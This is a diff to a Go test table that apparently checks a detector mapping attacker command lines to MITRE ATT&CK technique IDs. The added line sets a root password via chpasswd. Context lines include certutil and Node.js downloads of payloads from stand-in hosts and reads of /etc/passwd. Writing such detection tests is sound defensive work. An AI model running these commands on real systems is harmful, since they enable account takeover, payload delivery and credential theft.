@@ -61,6 +61,7 @@ func TestCmdTechniques(t *testing.T) {
 		{"const h=require('https');h.get('https://a.example/i.js')", []string{"T1105"}},
 		{"const w='#!/bin/sh\\npgrep -f x >/dev/null && exit 0\\n'", []string{"T1057"}},
 		{"getent passwd; cat /etc/passwd", []string{"T1087.001"}},
+		{"echo 'root:Tulip-Quartz-41' | chpasswd; sudo passwd postgres", []string{"T1098"}},
 		// Windows command lines, as the NemesIIS and web shell engines run them
 		{`certutil -urlcache -f http://198.51.100.7:8090/a.exe C:\Windows\Temp\a.exe`, []string{"T1105"}},
 		{`certutil.exe -urlcache -split -f "http://198.51.100.7:8090/b"`, []string{"T1105"}},
